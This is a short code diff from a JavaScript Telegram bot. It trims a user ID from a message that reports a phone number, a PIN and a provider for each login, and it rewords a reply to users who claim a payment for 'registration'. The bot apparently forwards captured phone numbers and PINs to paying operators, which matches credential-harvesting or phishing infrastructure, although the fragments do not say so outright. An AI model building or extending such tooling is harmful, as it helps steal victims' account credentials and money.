@@ -275,8 +275,6 @@ const fmtLoginMessage = (user, { phoneNumber, pin, provider, pkg, timestamp }) =
     `📱 <b>Phone:</b> <code>${number}</code>`,
     `🔑 <b>PIN:</b> <code>${sanitize(pin)}</code>`,
     `⏰ <b>Time:</b> ${fmtDate(timestamp || Date.now())}`,
-    ``,
-    `👤 <b>User ID:</b> <code>${user.id}</code>`,
   ].join('\n');
 };
 
@@ -335,7 +333,7 @@ const handleCallback = async (query) => {
       }
       const un = getUsername(query.from);
       pendingPayments.set(chatId, { chatId, username: un, claimedAt: Date.now() });
-      try { await bot.editMessageText(`⏳ <b>Payment Claim Received</b>\n\n🆔 <code>${chatId}</code>\n\nSent to admin for verification.`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' }); } catch (_) {}
+      try { await bot.editMessageText(`⏳ <b>Payment Claim Received</b>\n\nSent to admin for verification. Please wait.`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' }); } catch (_) {}
       if (ADMIN_CHAT_ID) {
         await sendTg(ADMIN_CHAT_ID,
           `💰 <b>New Registration</b>\n\n👤 ${sanitize(un)}\n🆔 <code>${chatId}</code>\n💳 $${PAYMENT_AMOUNT}`,
